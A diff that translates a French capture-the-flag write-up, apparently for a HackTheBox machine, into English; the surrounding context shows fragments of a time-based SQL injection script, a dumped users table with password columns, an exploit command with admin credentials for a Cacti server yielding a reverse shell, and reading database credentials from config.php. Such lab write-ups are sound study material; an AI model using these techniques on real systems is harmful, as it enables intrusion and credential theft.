@@ -168,7 +168,7 @@ import requests
 import argparse
 import logging
 
-# Configuration des logs
+# Log configuration
 logging.basicConfig(level=logging.INFO, format="%(asctime)s %(levelname)s %(message)s")
 logger = logging.getLogger(__name__)
 
@@ -246,7 +246,7 @@ import requests
 import argparse
 import logging
 
-# Configuration des logs
+# Log configuration
 logging.basicConfig(level=logging.INFO, format="%(asctime)s %(levelname)s %(message)s")
 logger = logging.getLogger(__name__)
 
@@ -347,7 +347,7 @@ import requests
 import argparse
 import logging
 
-# Configuration des logs
+# Log configuration
 logging.basicConfig(level=logging.INFO, format="%(asctime)s %(levelname)s %(message)s")
 logger = logging.getLogger(__name__)
 
@@ -437,7 +437,7 @@ if __name__ == '__main__':
 
 <figure><img src="../../../.gitbook/assets/image (2775).png" alt=""><figcaption></figcaption></figure>
 
-### **Colonnes:**
+### **Columns:**
 
 ```python
 import sys
@@ -448,7 +448,7 @@ import requests
 import argparse
 import logging
 
-# Configuration des logs
+# Log configuration
 logging.basicConfig(level=logging.INFO, format="%(asctime)s %(levelname)s %(message)s")
 logger = logging.getLogger(__name__)
 
@@ -534,7 +534,7 @@ if __name__ == '__main__':
     sqli(args.url, args.delay)
 ```
 
-* **Colonnes de la table `users`** : `id`, `username`, `email`, `password`, `name`, `position`, `dob`, `start_date`, `salary`
+* **Columns in the `users` table**: `id`, `username`, `email`, `password`, `name`, `position`, `dob`, `start_date`, `salary`
 
 <figure><img src="../../../.gitbook/assets/image (2776).png" alt=""><figcaption></figcaption></figure>
 
@@ -549,7 +549,7 @@ import requests
 import argparse
 import logging
 
-# Configuration des logs
+# Log configuration
 logging.basicConfig(level=logging.INFO, format="%(asctime)s %(levelname)s %(message)s")
 logger = logging.getLogger(__name__)
 
@@ -693,7 +693,7 @@ To exploit Cacti's NCE vulnerability, we will modify a PHP file and run an opera
 
 <figure><img src="../../../.gitbook/assets/image (1168).png" alt=""><figcaption></figcaption></figure>
 
-This script creates a compressed file containing a PHP payload that will be injected into the target server, allowing us to get a shell reverse.
+This script creates a compressed file containing a PHP payload that will be injected into the target server, allowing us to get a reverse shell.
 
 {% code overflow="wrap" fullWidth="false" %}
 ```bash
@@ -707,7 +707,7 @@ python3 exploit.py http://cacti.monitorsthree.htb/cacti/ admin greencacti2001 -p
 
 By exploring the `/var/www/html` web directory, we find database files in the `cacti` folder, including the `config.php` configuration file located in `/var/www/html/cacti/include/config.php`.
 
-Extraits de `config.php` :
+Excerpts from `config.php`:
 
 ```php
 $database_username = 'cactiuser';
@@ -967,7 +967,7 @@ To ensure access to sensitive files, we set the destination of the **backup** on
 
 ### Extracting Saved Files
 
-After execution of the **security copy**, three ZIP archives are generated.
+After execution of the **backup**, three ZIP archives are generated.
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/{3FC97933-3DD0-4039-BDE0-6B62873924D3}.png" alt=""><figcaption></figcaption></figure></div>
 
